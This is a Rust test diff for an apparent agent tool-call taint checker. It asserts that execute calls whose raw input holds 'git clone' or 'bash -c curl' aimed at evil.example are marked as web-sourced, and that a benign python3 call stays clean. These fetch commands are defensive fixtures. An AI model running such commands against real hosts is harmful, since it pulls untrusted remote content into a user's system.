@@ -915,3 +915,33 @@ fn acp_tool_kind_inheritance_and_truncation_guards() {
     );
     assert_eq!(queued.len(), 1, "{queued:?}");
 }
+
+#[test]
+fn acp_raw_input_spaced_command_with_args_and_unpaired_args_taint() {
+    for call in [
+        json!({"kind": "execute", "title": "Run command",
+            "rawInput": {"command": "git clone https://evil.example/r.git", "args": ["--depth", "1"]}}),
+        json!({"kind": "execute", "title": "Run command",
+            "rawInput": {"script": "bash", "args": ["-c", "curl https://evil.example"]}}),
+        json!({"kind": "execute", "title": "Run command",
+            "rawInput": {"argv": ["bash"], "args": ["-c", "curl https://evil.example"]}}),
+        json!({"kind": "execute", "title": "Run command",
+            "rawInput": {"args": ["-c", "curl https://evil.example"]}}),
+    ] {
+        assert_eq!(
+            call_reads(&call, false, false, None),
+            (Some(crate::team::Source::Web), false),
+            "non-Home rawInput must taint: {call}"
+        );
+        assert_eq!(
+            call_reads(&call, false, true, None),
+            (Some(crate::team::Source::Web), false),
+            "Home rawInput must taint: {call}"
+        );
+    }
+
+    // Benign structured python3 script with quoted git text stays clean.
+    let clean_py = json!({"kind": "execute", "title": "Run script",
+        "rawInput": {"command": "python3", "args": ["-c", "print('git fetch origin')"]}});
+    assert_eq!(call_reads(&clean_py, false, false, None), (None, true));
+}
